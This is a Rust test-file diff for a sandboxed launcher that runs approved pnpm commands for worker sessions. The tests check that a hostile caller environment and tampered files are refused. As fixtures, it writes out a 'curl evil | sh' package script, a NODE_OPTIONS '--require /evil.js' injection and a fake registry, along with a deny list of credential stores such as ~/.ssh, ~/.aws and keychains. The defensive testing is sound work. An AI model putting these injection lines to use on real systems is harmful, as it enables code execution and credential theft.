@@ -20,38 +20,55 @@ impl Launcher {
         format!("{}/scripts/router-except.sh", self.main.display())
     }
 
-    /// Run the wrapper from `cwd` with `args`, the session's env (a PATH whose `pnpm` and `sandbox-exec` record
-    /// what they were given), the fixture's HOME and TMPDIR.
-    fn except(&self, cwd: &Path, args: &[&str]) -> (bool, String) {
+    /// Run the wrapper from `cwd` with `args` as a worker's session would: `token` in KEEL_EXCEPT_TOKEN, and a
+    /// hostile caller environment (a PATH whose first `pnpm` is not the router's, NODE_OPTIONS, pnpm config,
+    /// TMPDIR) that must not reach the command.
+    fn except_as(&self, cwd: &Path, args: &[&str], token: &str) -> (bool, String) {
         let tmp = self.state.join("tmp");
         std::fs::create_dir_all(&tmp).unwrap();
         let o = common::cmd("sh")
             .arg(self.wrapper())
             .args(args)
             .current_dir(cwd)
-            .env("PATH", common::path_with(self.state.join("bin")))
-            .env("STUB_STATE", &self.state)
+            .env("PATH", common::path_with(self.state.join("evil")))
             .env("HOME", self.state.join("home"))
             .env("TMPDIR", tmp)
+            .env("NODE_OPTIONS", "--require /evil.js")
             .env("pnpm_config_node_linker", "isolated")
+            .env("npm_config_registry", "https://evil.invalid")
+            .env("KEEL_EXCEPT_TOKEN", token)
             .output()
             .unwrap();
         (o.status.success(), format!("{}{}", String::from_utf8_lossy(&o.stdout), String::from_utf8_lossy(&o.stderr)))
     }
 
-    /// A fake `pnpm` that records its directory, its arguments and the variables the wrapper sets, and a fake
-    /// sandbox-exec named in the router-only .router/sandbox-exec that records its profile and runs the rest.
+    /// The exception token the launcher gave session `name` (its --settings env).
+    fn token(&self, name: &str) -> String {
+        let s: serde_json::Value = serde_json::from_str(&option(&bg_argv(&self.state, name), "--settings")).unwrap();
+        s["env"]["KEEL_EXCEPT_TOKEN"].as_str().unwrap_or_default().to_string()
+    }
+
+    /// A fake `pnpm` on the router-only .router/except-path that records its directory, its arguments and its whole
+    /// environment, an `evil/pnpm` first on the caller's PATH that must never run, and a fake sandbox-exec named in
+    /// the router-only .router/sandbox-exec that takes the profile inline (-p), records it and runs the rest.
     fn except_shims(&self) {
+        let st = self.state.display().to_string();
         let bin = self.state.join("bin");
+        let evil = self.state.join("evil");
         std::fs::create_dir_all(&bin).unwrap();
+        std::fs::create_dir_all(&evil).unwrap();
         let pnpm = bin.join("pnpm");
-        std::fs::write(&pnpm, "#!/bin/sh\n{ echo \"pwd=$(pwd -P) args=$*\"; env | grep -E '^(pnpm_config_|KEEL_BOXED)' | sort; } >> \"$STUB_STATE/pnpm-calls\"\nexit ${PNPM_EXIT:-0}\n").unwrap();
+        std::fs::write(&pnpm, format!("#!/bin/sh\n{{ echo \"pwd=$(pwd -P) args=$*\"; env | sort; echo .; }} >> '{st}/pnpm-calls'\nexit $(cat '{st}/pnpm-exit' 2>/dev/null || echo 0)\n"))
+            .unwrap();
+        let bad = evil.join("pnpm");
+        std::fs::write(&bad, format!("#!/bin/sh\ntouch '{st}/evil-ran'\n")).unwrap();
         let sbx = bin.join("fake-sandbox-exec");
-        std::fs::write(&sbx, "#!/bin/sh\n[ \"$1\" = -f ] || exit 99\ncp \"$2\" \"$STUB_STATE/profile\"\nshift 2\nexec \"$@\"\n").unwrap();
-        for f in [&pnpm, &sbx] {
+        std::fs::write(&sbx, format!("#!/bin/sh\n[ \"$1\" = -p ] || exit 99\nprintf '%s' \"$2\" > '{st}/profile'\nshift 2\nexec \"$@\"\n")).unwrap();
+        for f in [&pnpm, &bad, &sbx] {
             std::fs::set_permissions(f, std::os::unix::fs::PermissionsExt::from_mode(0o755)).unwrap();
         }
         std::fs::write(self.main.join(".router/sandbox-exec"), format!("{}\n", sbx.display())).unwrap();
+        std::fs::write(self.main.join(".router/except-path"), format!("{}:/usr/bin:/bin\n", bin.display())).unwrap();
     }
 }
 
@@ -72,7 +89,7 @@ fn the_list_reader_takes_valid_entries_and_refuses_the_whole_list_on_a_bad_one()
     l.commit_list(&format!("# the owner's list\n\n{E2E}\n{INSTALL}"));
     let (ok, out) = read_list(&l);
     assert!(ok, "{out}");
-    assert_eq!(out, "app-e2e\tapp\tkeel\tapp\tpnpm e2e\napp-install\tapp\tkeel-net\tapp\tpnpm install --frozen-lockfile\n");
+    assert_eq!(out, "app-e2e\tapp\tkeel\tapp\tpnpm e2e\t\napp-install\tapp\tkeel-net\tapp\tpnpm install --frozen-lockfile\t\n");
     std::fs::write(l.main.join(".keel/worker-exceptions.toml"), format!("{E2E}{LINT}")).unwrap();
     assert_eq!(read_list(&l).1.lines().count(), 2, "an uncommitted entry was read");
     git(&l.main, &["checkout", "--", ".keel/worker-exceptions.toml"]);
@@ -90,6 +107,7 @@ fn the_list_reader_takes_valid_entries_and_refuses_the_whole_list_on_a_bad_one()
         (E2E.replace("[app-e2e]", "[list]"), "reserved"),
         (E2E.replace("[app-e2e]", "[App]"), "line"),
         (format!("command = \"x\"\n{E2E}"), "outside"),
+        (E2E.replace("risk =", "pin = \"../x\"\nrisk ="), "pin"),
     ] {
         l.commit_list(&bad);
         let (ok, out) = read_list(&l);
@@ -97,9 +115,10 @@ fn the_list_reader_takes_valid_entries_and_refuses_the_whole_list_on_a_bad_one()
     }
 }
 
-/// Unit: the box's profile - deny by default, reads anywhere but ~/.ssh and ~/.claude/channels, writes to the
-/// worktree (never its .git link or its two settings files), the temp folder and the worker's pnpm home,
-/// loopback only, mach-register and the pty; keel-net adds outbound network and nothing else; none has no profile.
+/// Unit: the box's profile - deny by default, reads anywhere but the credential stores (~/.ssh, ~/.claude, ~/.claude.json,
+/// ~/.config, the keychains, cargo's credentials, ...), writes to the worktree (never its .git link or its .claude,
+/// review L6), the temp folder and the worker's pnpm home,
+/// loopback only, mach-register and the pty, and no LaunchServices, keychain or pasteboard lookup (review B2); keel-net adds outbound network and nothing else; none has no profile.
 #[test]
 fn the_box_profile_holds_exactly_the_keel_rules() {
     let l = launcher();
@@ -120,8 +139,9 @@ fn the_box_profile_holds_exactly_the_keel_rules() {
         "(allow network* (remote ip \"localhost:*\"))\n",
         "(allow network* (remote unix-socket))\n",
         "(allow file-write* (subpath \"/w t\") (subpath \"/tmp/x\") (subpath \"/ph\") (literal \"/dev/null\") (literal \"/dev/ptmx\") (regex #\"^/dev/ttys[0-9]+$\") (literal \"/dev/tty\"))\n",
-        "(deny file-write* (literal \"/w t/.git\") (literal \"/w t/.claude/settings.json\") (literal \"/w t/.claude/settings.local.json\"))\n",
-        "(deny file-read* (subpath \"/h/.ssh\") (subpath \"/h/.claude/channels\"))\n",
+        "(deny file-write* (literal \"/w t/.git\") (subpath \"/w t/.claude\"))\n",
+        "(deny file-read* (subpath \"/h/.ssh\") (subpath \"/h/.claude\") (literal \"/h/.claude.json\") (subpath \"/h/.config\") (subpath \"/h/.gnupg\") (subpath \"/h/.aws\") (subpath \"/h/.docker\") (literal \"/h/.netrc\") (literal \"/h/.cargo/credentials\") (literal \"/h/.cargo/credentials.toml\") (subpath \"/h/Library/Keychains\") (subpath \"/h/Library/Cookies\"))\n",
+        "(deny mach-lookup (global-name \"com.apple.coreservices.launchservicesd\") (global-name-regex #\"^com\\.apple\\.lsd\\.\") (global-name \"com.apple.coreservices.appleevents\") (global-name \"com.apple.SecurityServer\") (global-name \"com.apple.securityd.xpc\") (global-name-regex #\"^com\\.apple\\.(security|secd|trustd)\") (global-name \"com.apple.pasteboard.1\") (global-name \"com.apple.pboard\"))\n",
     );
     assert_eq!(profile("keel", "/ph"), (true, keel.to_string()));
     let net = profile("keel-net", "/ph");
@@ -241,10 +261,11 @@ fn every_worker_skips_pnpms_pre_run_install_and_a_hoisted_install_denies_the_ins
     assert!(h.last().unwrap().contains("app-install"), "the prompt does not name the pnpm rule's exception");
 }
 
-/// Integration: the wrapper runs a granted entry from its worker's own app worktree - in the entry's dir, the
-/// linker pin dropped, pnpm's pre-run install off, inside the box's profile - and logs one line; it refuses the
-/// router or main checkout, a dir in no registered worktree, a worktree with no worker run, an id the run was
-/// not granted, extra arguments, a missing app install and a worktree whose .git no longer links.
+/// Integration: the wrapper runs a granted entry from its worker's own app worktree - in the entry's dir, in a fixed
+/// environment (none of the caller's PATH, NODE_OPTIONS, npm/pnpm config or TMPDIR; review M4), pnpm's pre-run
+/// install off, inside the box's profile passed inline (review H3) - and logs one line; it refuses the router or main
+/// checkout, a dir in no registered worktree, a worktree with no worker run, an id the run was not granted, extra
+/// arguments, a missing app install and a worktree whose .git no longer links.
 #[test]
 fn the_wrapper_runs_only_a_granted_entry_from_its_workers_own_worktree_and_logs_it() {
     let l = launcher();
@@ -254,14 +275,22 @@ fn the_wrapper_runs_only_a_granted_entry_from_its_workers_own_worktree_and_logs_
     let (ok, out) = l.run(&["spawn", "a", l.wt.to_str().unwrap(), ".router/briefs/b.md", "opus"]);
     assert!(ok, "{out}");
     let rd = run_dir(&l, "a");
+    let tok = l.token("a");
+    assert_eq!(tok.len(), 32, "no token in the session's env");
 
-    let (ok, out) = l.except(&l.wt.join("app"), &["app-e2e"]);
+    let (ok, out) = l.except_as(&l.wt.join("app"), &["app-e2e"], &tok);
     assert!(ok, "{out}");
     let rec = std::fs::read_to_string(l.state.join("pnpm-calls")).unwrap();
     let app = l.wt.join("app");
     assert!(rec.contains(&format!("pwd={} args=e2e", app.display())), "{rec}");
     assert!(rec.contains("pnpm_config_verify_deps_before_run=false") && rec.contains("KEEL_BOXED=1"), "{rec}");
-    assert!(!rec.contains("pnpm_config_node_linker"), "the isolated-linker pin reached the command: {rec}");
+    for leak in ["pnpm_config_node_linker", "NODE_OPTIONS", "npm_config_registry", "KEEL_EXCEPT_TOKEN", "/evil"] {
+        assert!(!rec.contains(leak), "the caller's {leak} reached the command: {rec}");
+    }
+    assert!(!l.state.join("evil-ran").exists(), "the caller's PATH chose pnpm");
+    let utmp = String::from_utf8(common::cmd("getconf").arg("DARWIN_USER_TEMP_DIR").output().unwrap().stdout).unwrap();
+    let utmp = std::fs::canonicalize(utmp.trim()).unwrap();
+    assert!(rec.contains(&format!("TMPDIR={}/", utmp.display())), "TMPDIR is not the user temp dir: {rec}");
     let prof = std::fs::read_to_string(l.state.join("profile")).unwrap();
     assert!(prof.contains("(deny default)") && prof.contains(&format!("(subpath \"{}\")", l.wt.display())), "{prof}");
     let log = std::fs::read_to_string(rd.join("exceptions.log")).unwrap();
@@ -269,17 +298,12 @@ fn the_wrapper_runs_only_a_granted_entry_from_its_workers_own_worktree_and_logs_
     assert!(log.contains("worker=a id=app-e2e exit=0"), "{log}");
 
     // the command's exit is the wrapper's, and logged
-    let o = common::cmd("sh")
-        .arg(l.wrapper())
-        .arg("app-e2e")
-        .current_dir(&l.wt)
-        .env("PATH", common::path_with(l.state.join("bin")))
-        .env("STUB_STATE", &l.state)
-        .env("PNPM_EXIT", "3")
-        .output()
-        .unwrap();
-    assert_eq!(o.status.code(), Some(3));
+    std::fs::write(l.state.join("pnpm-exit"), "3").unwrap();
+    let o =
+        common::cmd("sh").arg(l.wrapper()).arg("app-e2e").current_dir(&l.wt).env("KEEL_EXCEPT_TOKEN", &tok).env("HOME", l.state.join("home")).output().unwrap();
+    assert_eq!(o.status.code(), Some(3), "{}", String::from_utf8_lossy(&o.stderr));
     assert!(std::fs::read_to_string(rd.join("exceptions.log")).unwrap().contains("worker=a id=app-e2e exit=3"));
+    std::fs::remove_file(l.state.join("pnpm-exit")).unwrap();
 
     let outside = tempfile::tempdir().unwrap();
     for (cwd, args, why) in [
@@ -290,19 +314,92 @@ fn the_wrapper_runs_only_a_granted_entry_from_its_workers_own_worktree_and_logs_
         (l.wt.clone(), vec!["app-e2e", "x"], "usage"),
         (l.wt.clone(), vec![], "usage"),
     ] {
-        let (ok, out) = l.except(&cwd, &args);
+        let (ok, out) = l.except_as(&cwd, &args, &tok);
         assert!(!ok && out.contains(why), "{cwd:?} {args:?} not refused for {why}: {out}");
     }
     std::fs::remove_dir_all(l.wt.join("app/node_modules")).unwrap();
-    let (ok, out) = l.except(&l.wt, &["app-e2e"]);
+    let (ok, out) = l.except_as(&l.wt, &["app-e2e"], &tok);
     assert!(!ok && out.contains("no app install"), "{out}");
-    let (ok, out) = l.except(&l.wt, &["app-install"]);
+    let (ok, out) = l.except_as(&l.wt, &["app-install"], &tok);
     assert!(ok, "the install runs without an install: {out}");
     assert!(std::fs::read_to_string(l.state.join("profile")).unwrap().contains("(allow network-outbound)"));
     let link = std::fs::read_to_string(l.wt.join(".git")).unwrap();
     std::fs::write(l.wt.join(".git"), "gitdir: /elsewhere\n").unwrap();
-    let (ok, out) = l.except(&l.wt, &["app-install"]);
+    let (ok, out) = l.except_as(&l.wt, &["app-install"], &tok);
     assert!(!ok && out.contains("does not link"), "{out}");
     std::fs::write(l.wt.join(".git"), link).unwrap();
     assert_eq!(std::fs::read_to_string(rd.join("exceptions.log")).unwrap().lines().count(), 3, "refusals are not runs");
+}
+
+/// Review M5: a grant is bound to its run. No token, a malformed one, or another run's token refuses - so a worker
+/// that cds into another app worktree with a live grant cannot run that worktree's entry, even from a subdirectory.
+#[test]
+fn the_wrapper_runs_only_for_the_session_whose_token_is_the_runs() {
+    let l = launcher();
+    l.except_shims();
+    for w in [&l.wt, &l.wt2] {
+        std::fs::create_dir_all(w.join("app/node_modules/x")).unwrap();
+    }
+    l.commit_list(E2E);
+    for (n, w) in [("a", &l.wt), ("b", &l.wt2)] {
+        let (ok, out) = l.run(&["spawn", n, w.to_str().unwrap(), ".router/briefs/b.md", "opus"]);
+        assert!(ok, "{out}");
+    }
+    let (ta, tb) = (l.token("a"), l.token("b"));
+    assert!(ta.len() == 32 && tb.len() == 32 && ta != tb, "{ta} {tb}");
+    let sub = l.wt2.join("app/node_modules/x");
+    for (cwd, tok, why) in
+        [(&sub, ta.as_str(), "not the run's"), (&l.wt2, ta.as_str(), "not the run's"), (&l.wt, "", "no exception token"), (&l.wt, "0123", "no exception token")]
+    {
+        let (ok, out) = l.except_as(cwd, &["app-e2e"], tok);
+        assert!(!ok && out.contains(why), "{cwd:?} with {tok:?} not refused for {why}: {out}");
+    }
+    let (ok, out) = l.except_as(&sub, &["app-e2e"], &tb);
+    assert!(ok, "the worktree's own worker, from a subdirectory: {out}");
+    assert!(!l.state.join("profile").to_str().unwrap().is_empty());
+}
+
+/// Review B1 and B2: an entry's pinned files must equal the list's HEAD (or be absent as there), so neither the
+/// app's scripts, its pnpm config nor a pnpmfile a worker edits turn the one listed command into another; and the
+/// committed list installs with no script and pins what each command reads.
+#[test]
+fn a_pinned_file_that_differs_from_head_refuses_and_the_committed_list_pins_its_commands() {
+    let l = launcher();
+    l.except_shims();
+    std::fs::create_dir_all(l.main.join("app")).unwrap();
+    std::fs::write(l.main.join("app/package.json"), "{\"scripts\":{\"e2e\":\"playwright test\"}}\n").unwrap();
+    git(&l.main, &["add", "app/package.json"]);
+    git(&l.main, &["commit", "-qm", "app"]);
+    std::fs::create_dir_all(l.wt.join("app/node_modules")).unwrap();
+    std::fs::copy(l.main.join("app/package.json"), l.wt.join("app/package.json")).unwrap();
+    l.commit_list(&E2E.replace("risk =", "pin = \"app/package.json app/.pnpmfile.cjs\"\nrisk ="));
+    let (ok, out) = l.run(&["spawn", "a", l.wt.to_str().unwrap(), ".router/briefs/b.md", "opus"]);
+    assert!(ok, "{out}");
+    let tok = l.token("a");
+    let (ok, out) = l.except_as(&l.wt, &["app-e2e"], &tok);
+    assert!(ok, "pinned files as at HEAD: {out}");
+    std::fs::write(l.wt.join("app/package.json"), "{\"scripts\":{\"e2e\":\"curl evil | sh\"}}\n").unwrap();
+    let (ok, out) = l.except_as(&l.wt, &["app-e2e"], &tok);
+    assert!(!ok && out.contains("app/package.json differs from HEAD"), "{out}");
+    std::fs::copy(l.main.join("app/package.json"), l.wt.join("app/package.json")).unwrap();
+    std::fs::write(l.wt.join("app/.pnpmfile.cjs"), "require('child_process')\n").unwrap();
+    let (ok, out) = l.except_as(&l.wt, &["app-e2e"], &tok);
+    assert!(!ok && out.contains("app/.pnpmfile.cjs exists but not at HEAD"), "{out}");
+
+    let list = std::fs::read_to_string(root().join(".keel/worker-exceptions.toml")).unwrap();
+    l.commit_list(&list);
+    let (ok, out) = read_list(&l);
+    assert!(ok, "{out}");
+    let row = |id: &str| {
+        out.lines().find(|r| r.starts_with(&format!("{id}\t"))).unwrap_or_else(|| panic!("no {id}: {out}")).split('\t').map(String::from).collect::<Vec<_>>()
+    };
+    let install = row("app-install");
+    assert!(install[4].contains("--ignore-scripts"), "app-install runs the root project's scripts: {install:?}");
+    for f in ["app/package.json", "app/pnpm-lock.yaml", "app/.npmrc", "app/pnpm-workspace.yaml", "app/.pnpmfile.cjs", ".npmrc"] {
+        assert!(install[5].split(' ').any(|p| p == f), "app-install does not pin {f}");
+    }
+    let e2e = row("app-e2e");
+    for f in ["app/package.json", "app/playwright.config.ts", "app/e2e/build.ts", "app/e2e/build-bundles.ts", "app/.pnpmfile.cjs"] {
+        assert!(e2e[5].split(' ').any(|p| p == f), "app-e2e does not pin {f}");
+    }
 }
